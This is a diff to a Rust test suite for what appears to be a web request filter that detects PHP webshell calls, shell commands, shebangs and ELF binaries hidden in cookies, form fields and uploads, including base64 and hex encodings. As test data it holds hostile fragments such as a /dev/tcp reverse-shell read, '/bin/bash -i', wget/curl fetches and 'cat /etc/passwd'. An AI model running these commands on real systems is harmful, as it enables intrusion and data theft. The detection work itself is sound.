@@ -125,6 +125,50 @@ fn what_a_cookie_may_carry() {
     }
 }
 
+/// The same words, however they are written. As `curl -b` sends them (a space is a space), as `setcookie` does, as a
+/// form does, in base64 behind one, two and three other bytes, in base64 twice, in hex.
+#[test]
+fn each_way_to_write_a_word() {
+    let (php, shell) = (["base64_decode('x')", "shell_exec('id')", "$_POST['a']", "$_REQUEST[a]", "gzinflate($a)"], ["cat </dev/tcp/192.0.2.1/9", "/bin/bash -i", "wget http://a.gr/x", "curl http://a.gr/x"]);
+    let more_php = ["create_function('', $a)", "passthru('id')", "proc_open($a)", "file_put_contents($a)", "@eval($_GET[0])", "$_COOKIE[a]"];
+    let more_shell = ["/bin/sh -c id", "python -c 'import os'", "python3 -c 'import os'", "cat /etc/passwd", "chmod +x a", "uname -a"];
+    let kinds = [("PHP", php.to_vec(), true), ("SHELL", shell.to_vec(), true), ("PHP", more_php.to_vec(), false), ("SHELL", more_shell.to_vec(), false)];
+    for (kind, words, twice) in kinds {
+        for w in words {
+            let hit = |v: &str, tag: String| assert_eq!(cookie(&format!("a=1; k={v}; z=1")), format!("449:{tag}"), "{w}: {v}");
+            hit(&format!("x {w}"), kind.into());
+            hit(&sent(format!("x {w}").as_bytes()), kind.into());
+            hit(&sent(format!("x {w}").as_bytes()).replace("%20", "+"), kind.into());
+            for before in ["..", "...", "...."] {
+                let one = b64(format!("{before}{w} ....").as_bytes());
+                hit(&sent(one.as_bytes()), format!("B64_{kind}"));
+                if twice {
+                    hit(&sent(b64(one.as_bytes()).as_bytes()), format!("B64B64_{kind}"));
+                }
+            }
+        }
+    }
+    for w in ["/dev/tcp/", "/bin/sh", "wget http://a.gr"] {
+        assert_eq!(cookie(&format!("k={}", hex(w.as_bytes()))), "449:HEX_SHELL", "{w}");
+    }
+    for w in ["system('id')", "assert($a)", "gzinflate($a)", "$_COOKIE[0]"] {
+        assert_eq!(cookie(&format!("k={}", hex(w.as_bytes()))), "449:HEX_PHP", "{w}");
+    }
+    for w in ["gzuncompress", "gzdecode", "pcntl_exec", "call_user_func", "move_uploaded_file", "assert"] {
+        assert_eq!(cookie(&format!("k={}", b64(w.as_bytes()).trim_end_matches('='))), "449:B64_FUNC", "{w}");
+    }
+}
+
+/// The order is the rule's: what a whole cookie is before what stands in one.
+#[test]
+fn which_tag_is_told() {
+    let code = b64(b"<?php x();");
+    assert_eq!(cookie(&format!("U={code}; 77=array11")), "449:COUNT");
+    assert_eq!(cookie(&format!("77=array11; U={code}")), "449:COUNT");
+    assert_eq!(cookie(&format!("a={}; b=eval($x)", b64(b"shell_exec"))), "449:B64_FUNC");
+    assert_eq!(cookie(&format!("U={code}; b=eval($x)")), "449:PHP");
+}
+
 /// What browsers send to the sites: sessions, consents, carts, settings, tokens.
 #[test]
 fn cookies_of_visitors() {
@@ -142,6 +186,12 @@ fn cookies_of_visitors() {
         format!("laravel_session={}", sent(session.as_bytes())),
         format!("cart={}", sent(cart.as_bytes())),
         format!("h={}", hex(b"0123456789 a plain text")),
+        "sbjs_first_add=fd%3D2026-12-30%7C%7C%7Cep%3Dhttps%3A%2F%2Fa.gr%2Fkb%2Fenable-shell_exec-php%2F".into(),
+        "q=medieval%28art%29; r=medieval(art); s=assert(ion)".into(),
+        "u=https%3A%2F%2Fa.gr%2Fblog%2Fbin%2Fbash-scripting; v=/usr/bin/bashful; w=/bin/shoes".into(),
+        "theme=c3lzdGVt; t=ZGFyaw==".into(),
+        // a Laravel cookie by chance: the short needles of `$_GET[` are left out for these
+        "xsrf=eyJpdiI6InZhbHVlIjoiUkZSMFZVd3dhMlE0Um1neUlp; y=RFR0VUwwa2Q4RmgyIi; z=kx0dfvf".into(),
         "jwt=eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiIxIn0.c2ln; e=; =x; ;;".into(),
     ] {
         assert_eq!(cookie(&v), "-", "{v}");
@@ -167,7 +217,9 @@ fn a_script_in_a_field() {
     let py = b"#!/usr/bin/env python3\nimport os\n";
     for (v, tag) in [
         (&py[..], "SCRIPT"), (b"#!/bin/sh\nid\n", "SCRIPT"), (b"#! /usr/bin/perl -w\n", "SCRIPT"), (b"\xef\xbb\xbf#!/bin/bash\n", "SCRIPT"),
-        (b"#!/usr/bin/env -S python3 -u\n", "SCRIPT"), (b"#!/usr/local/bin/python3.12\n", "SCRIPT"), (b"#!/bin/sh", "SCRIPT"),
+        (b"#!/usr/bin/env -S python3 -u\n", "SCRIPT"), (b"#!/usr/local/bin/python3.12\n", "SCRIPT"), (b"#!/bin/sh", "SCRIPT"), (b"#!/opt/alt/python311/bin/python3\n", "SCRIPT"), (b"#!/usr/local/cpanel/3rdparty/bin/perl\n", "SCRIPT"),
+        (b"#!/bin/ash\n", "SCRIPT"), (b"#!/bin/busybox sh\n", "SCRIPT"), (b"#!/usr/bin/php -q\n", "SCRIPT"), (b"#!//bin/sh\n", "SCRIPT"), (b"#!/usr/bin/env -S PATH=/tmp python3\n", "SCRIPT"),
+        (b64(b"#!/opt/alt/python311/bin/python3\n").as_bytes(), "B64_SCRIPT"),
         (b64(py).as_bytes(), "B64_SCRIPT"), (b64(b"\x7fELF\x02\x01\x01\0\0\0").as_bytes(), "B64_ELF"),
     ] {
         let want = format!("451:{tag}");
@@ -242,6 +294,8 @@ fn a_program_uploaded() {
         ("photo.jpg", elf, "450:ELF"),
         ("defunct", elf, "450:ELF"),
         ("notes.txt", b"#!/usr/bin/python3\nimport os", "450:SCRIPT"),
+        ("notes.txt", b"\xef\xbb\xbf#!/bin/bash\nid", "450:SCRIPT"),
+        ("run", b"#!/opt/alt/python311/bin/python3\n", "450:SCRIPT"),
         ("photo.jpg", b"\xff\xd8\xff\xe0 #!/bin/sh \x7fELF", "-"),
         ("notes.txt", b"how to: #!/bin/sh", "-"),
         ("a.elf.txt", b"x", "-"),
@@ -294,6 +348,10 @@ fn what_it_costs_at_worst() {
     for b in [long("a=%23!/usr/bin/env%20-S%20&", 32_000), format!("a=%23!/usr/bin/env{}", long("%20-S", 32_000)), format!("a=%23!{}/x", long("%20", 32_000))] {
         ask("POST", FORM, "", b.as_bytes());
     }
-    // about 2 ms with --release; a pattern that runs away would be seconds
-    assert!(start.elapsed().as_millis() < 2_000, "{:?}", start.elapsed());
+    let s = load(&[UPLOAD]);
+    for c in [long("#!", 32_000), format!("#!{}", long("a/", 32_000)), format!("#!/bin/env{}", long(" -S", 32_000)), format!("#!/bin/env{}", long(" A=b", 32_000))] {
+        upload(&s, &[&file("a", c.as_bytes())[..], b"--b--\r\n"].concat(), usize::MAX);
+    }
+    // a few ms with --release, and a debug build ten times that; a pattern that runs away would be seconds
+    assert!(start.elapsed().as_millis() < 500, "{:?}", start.elapsed());
 }
